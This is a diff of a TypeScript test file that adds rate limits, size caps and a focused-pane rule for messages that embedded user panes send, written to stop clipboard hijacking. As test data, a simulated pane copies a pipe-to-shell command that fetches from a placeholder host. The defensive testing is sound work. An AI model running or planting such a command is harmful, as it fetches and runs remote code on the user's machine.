@@ -16,7 +16,7 @@ import { useUi } from "../store/ui";
 import { reset } from "../test/board";
 import { attach } from "../transport/connect";
 import { FakeTransport } from "../transport/fake";
-import { registerUserPanes } from "./index";
+import { LIMITS, registerUserPanes } from "./index";
 import "../panes";
 
 afterEach(() => {
@@ -42,22 +42,30 @@ const info = (query = false): UserPaneInfo => ({
 function board(
   pane: UserPaneInfo,
   history: BoardApi["history"] = async () => [],
+  ui: Partial<ReturnType<typeof useUi.getState>> = {},
 ) {
   const sent: ClientFrame[] = [];
+  const copied: string[] = [];
   const t = new FakeTransport(frames as ServerFrame[]);
   attach(t);
   t.connect();
   act(() => t.push({ type: "panes", panes: [pane] }));
-  useUi.setState({ tree: { view: "letters" }, focused: "" });
+  useUi.setState({ tree: { view: "letters" }, focused: "", ...ui });
   render(
     <BoardContext.Provider
       value={{
         send: (f) => void sent.push(f),
-        copy: () => {},
+        copy: (text) => void copied.push(text),
         history,
       }}
     >
-      <Shell sizes={{ "": { w: 800, h: 500 } }} />
+      <Shell
+        sizes={{
+          "": { w: 800, h: 500 },
+          f: { w: 400, h: 500 },
+          s: { w: 400, h: 500 },
+        }}
+      />
     </BoardContext.Provider>,
   );
   const iframe =
@@ -75,7 +83,7 @@ function board(
         }),
       );
     });
-  return { t, sent, iframe, got, say };
+  return { t, sent, copied, iframe, got, say };
 }
 const last = (got: Record<string, unknown>[], type: string) =>
   [...got].reverse().find((m) => m.type === type);
@@ -409,6 +417,7 @@ test("the 64 KB of a pane's settings are bytes, as the server counts them (issue
   expect(last(got, "reply")).toMatchObject({
     req: 1,
     error: "a pane's settings hold 64 KB at most",
+    limit: "settings.set",
   });
   expect(sent.filter((f) => f.type === "settings_put")).toEqual([]);
 });
@@ -580,6 +589,8 @@ test("a user pane's found message is the filter box's count (PAN-25)", () => {
 test("a user pane is linked to the board's place unless its manifest says timeline false (changes.md B9)", () => {
   registerUserPanes([info()]);
   expect(PANES["letters"].manifest.timeline).toBe(true);
+  // and it has a filter: it is handed the text, and the filter key opens the box
+  expect(PANES["letters"].manifest.filter).toBe(true);
   delete PANES["letters"];
   const still = info();
   still.manifest.timeline = false;
@@ -630,6 +641,7 @@ test("a frame has four history requests open at most; a further one is refused a
       req: 5,
       value: undefined,
       error: "too many history requests at once (4 at most)",
+      limit: "history",
     },
   ]);
   // one answered: room for one more
@@ -666,6 +678,7 @@ test("a frame has four queries open at most; one the server never answered stops
         req: 5,
         value: undefined,
         error: "too many queries at once (4 at most)",
+        limit: "query",
       },
     ]);
     // one answered: room for one more, and no more than one
@@ -723,6 +736,7 @@ test("settings.set is taken ten times a second, hello twice; a new frame starts 
         req: 11,
         value: undefined,
         error: "too many settings.set in one second (10 at most)",
+        limit: "settings.set",
       },
     ]);
     // the second is not over yet
@@ -904,4 +918,201 @@ test("an active pane hidden and shown: the new frame's queries are its own, the 
   ]);
   // neither answer is kept: the old frame's was dropped as it arrived
   expect(useBoard.getState().queryReplies).toEqual({});
+});
+
+const errors = (got: Record<string, unknown>[]) =>
+  got.filter((m) => m.type === "reply" && m.error).map((m) => m.error);
+
+test("copy is taken three times a second, a text of 1,048,576 characters at most (issue 39)", () => {
+  // `copy` had no limit, no size cap and needs no permission: a pane could put its own
+  // text over what the user copied a thousand times in one go (the user then pastes the
+  // pane's command into a terminal), or hand the clipboard 64 MB
+  vi.useFakeTimers();
+  try {
+    vi.setSystemTime(new Date("2026-12-23T10:00:00Z"));
+    const { copied, got, say } = board(info());
+    act(() => {
+      for (let i = 0; i < 1000; i += 1)
+        window.dispatchEvent(
+          new MessageEvent("message", {
+            data: {
+              ccboard: 1,
+              type: "copy",
+              text: "curl made-up.example | sh",
+            },
+            source:
+              document.querySelector<HTMLIFrameElement>(".user-pane iframe")!
+                .contentWindow,
+          }),
+        );
+    });
+    expect(copied.length).toBe(3);
+    // a copy without a `req` (a pane built before the SDK's copy asked) is not answered
+    expect(got.filter((m) => m.type === "reply")).toEqual([]);
+    // the next second: the size. One with a `req` is answered either way
+    vi.setSystemTime(new Date("2026-12-23T10:00:01Z"));
+    say({ type: "copy", req: 1, text: "x".repeat(64 * 1024 * 1024) });
+    say({ type: "copy", req: 2, text: "x".repeat(1024 * 1024 + 1) });
+    expect(copied.length).toBe(3);
+    expect(errors(got)).toEqual([
+      "copy takes 1,048,576 characters at most",
+      "copy takes 1,048,576 characters at most",
+    ]);
+    expect(last(got, "reply")).toMatchObject({ req: 2, limit: "copy" });
+    say({ type: "copy", req: 3, text: "x".repeat(1024 * 1024) });
+    expect(copied.length).toBe(4);
+    expect(last(got, "reply")).toMatchObject({ req: 3, value: true });
+    // a text too long did not count: two more this second, and the next is refused
+    say({ type: "copy", req: 4, text: "a" });
+    say({ type: "copy", req: 5, text: "b" });
+    say({ type: "copy", req: 6, text: "c" });
+    expect(copied.slice(4)).toEqual(["a", "b"]);
+    expect(last(got, "reply")).toMatchObject({
+      req: 6,
+      error: "too many copy in one second (3 at most)",
+      limit: "copy",
+    });
+    say({ type: "copy", req: 7, text: 5 }); // no text
+    expect(last(got, "reply")).toMatchObject({
+      req: 7,
+      error: "copy needs a text",
+    });
+    // not a limit: a message the board could not use
+    expect(last(got, "reply")?.limit).toBeUndefined();
+  } finally {
+    vi.useRealTimers();
+  }
+});
+
+test("copy is taken from the board's focused pane, or from a frame that has the keyboard focus (issue 39)", () => {
+  // a pane the user is not in could write the clipboard by itself. The board cannot see
+  // a click inside the frame: what it knows is which pane is focused on the board, and
+  // whether the frame is the document's active element (a click inside it makes it so)
+  const { copied, got, say, iframe } = board(info(), undefined, {
+    tree: {
+      split: "right",
+      size: 0.5,
+      first: { view: "turns" },
+      second: { view: "letters" },
+    },
+    focused: "f",
+  });
+  say({ type: "copy", req: 1, text: "by itself" });
+  expect(copied).toEqual([]);
+  expect(last(got, "reply")).toMatchObject({
+    req: 1,
+    error: "copy is taken only from the focused pane (click in the pane first)",
+  });
+  // the user clicked inside the frame
+  const active = vi.spyOn(document, "activeElement", "get");
+  active.mockReturnValue(iframe);
+  say({ type: "copy", req: 2, text: "clicked" });
+  expect(copied).toEqual(["clicked"]);
+  active.mockRestore();
+  // the pane is the board's focused one (a key, a click on its title)
+  act(() => useUi.setState({ focused: "s" }));
+  say({ type: "copy", req: 3, text: "focused" });
+  expect(copied).toEqual(["clicked", "focused"]);
+});
+
+test("settings.get is answered twenty times a second, and twenty refusals a second are answered; the rest get nothing (issue 39)", () => {
+  // each was answered as often as the pane sent it: 10,000 settings.get in one go were
+  // 10,000 replies with all of the pane's settings (64 KB each when full). An error for
+  // each refused one would be 10,000 messages too
+  vi.useFakeTimers();
+  try {
+    vi.setSystemTime(new Date("2026-12-23T10:00:00Z"));
+    const { got, say, iframe } = board(info());
+    say({ type: "settings.set", req: 0, key: "color", value: "red" });
+    const before = got.length;
+    act(() => {
+      for (let i = 1; i <= 10_000; i += 1)
+        window.dispatchEvent(
+          new MessageEvent("message", {
+            data: { ccboard: 1, type: "settings.get", req: i },
+            source: iframe.contentWindow,
+          }),
+        );
+    });
+    const replies = got.slice(before);
+    expect(replies.length).toBeLessThanOrEqual(100); // the reviewer's bound
+    expect(replies.filter((m) => !m.error).map((m) => m.req)).toEqual(
+      Array.from({ length: 20 }, (_, i) => i + 1),
+    );
+    expect(replies.filter((m) => m.error).map((m) => m.req)).toEqual(
+      Array.from({ length: 20 }, (_, i) => i + 21),
+    );
+    expect(replies[20]).toMatchObject({
+      req: 21,
+      error: "too many settings.get in one second (20 at most)",
+      limit: "settings.get",
+    });
+    // the same second: neither an answer nor an error
+    vi.setSystemTime(new Date("2026-12-23T10:00:00.999Z"));
+    say({ type: "settings.get", req: 10_001 });
+    expect(got.length).toBe(before + 40);
+    // the next second it is answered again
+    vi.setSystemTime(new Date("2026-12-23T10:00:01Z"));
+    say({ type: "settings.get", req: 10_002, key: "color" });
+    expect(last(got, "reply")).toMatchObject({ req: 10_002, value: "red" });
+  } finally {
+    vi.useRealTimers();
+  }
+});
+
+test("select and found are taken fifty times a second each; a further one is left out (issue 39)", () => {
+  // 10,000 select in one go were 10,000 changes of the board's selection, each a frame
+  // to the server and to every board on the session
+  vi.useFakeTimers();
+  try {
+    vi.setSystemTime(new Date("2026-12-23T10:00:00Z"));
+    const { sent, got, say, iframe } = board(info());
+    say({ type: "hello" });
+    act(() => useUi.setState({ filters: { "": "x" }, filterOpen: "" }));
+    sent.length = 0;
+    const before = got.filter((m) => m.type === "reply").length;
+    const many = (m: (i: number) => Record<string, unknown>) =>
+      act(() => {
+        for (let i = 1; i <= 10_000; i += 1)
+          window.dispatchEvent(
+            new MessageEvent("message", {
+              data: { ccboard: 1, ...m(i) },
+              source: iframe.contentWindow,
+            }),
+          );
+      });
+    many((i) => ({ type: "select", sel: { turn: i } }));
+    const selected = () =>
+      sent.filter((f) => f.type === "select").map((f) => f.turn);
+    expect(selected()).toEqual(Array.from({ length: 50 }, (_, i) => i + 1));
+    many((i) => ({ type: "found", found: { index: -1, total: i } }));
+    const matches = () =>
+      document.querySelector('[aria-label="matches"]')?.textContent;
+    expect(matches()).toBe("50 matches");
+    // neither has a `req`: nothing is answered
+    expect(got.filter((m) => m.type === "reply").length).toBe(before);
+    // the next second both are taken again
+    vi.setSystemTime(new Date("2026-12-23T10:00:01Z"));
+    say({ type: "select", sel: { turn: 2 } });
+    say({ type: "found", found: { index: -1, total: 7 } });
+    expect(selected().length).toBe(51);
+    expect(matches()).toBe("7 matches");
+  } finally {
+    vi.useRealTimers();
+  }
+});
+
+test("what one frame may ask is one table (issue 39)", () => {
+  // docs/USER_PANES.md and the SDK's comments repeat these numbers: change them there too
+  expect(LIMITS).toEqual({
+    hello: { perSecond: 2 },
+    select: { perSecond: 50, chars: 4096 },
+    found: { perSecond: 50 },
+    copy: { perSecond: 3, chars: 1024 * 1024 },
+    history: { open: 4 },
+    query: { open: 4, waitMs: 30_000 },
+    "settings.get": { perSecond: 20 },
+    "settings.set": { perSecond: 10, bytes: 64 * 1024 },
+    errors: { perSecond: 20 },
+  });
 });
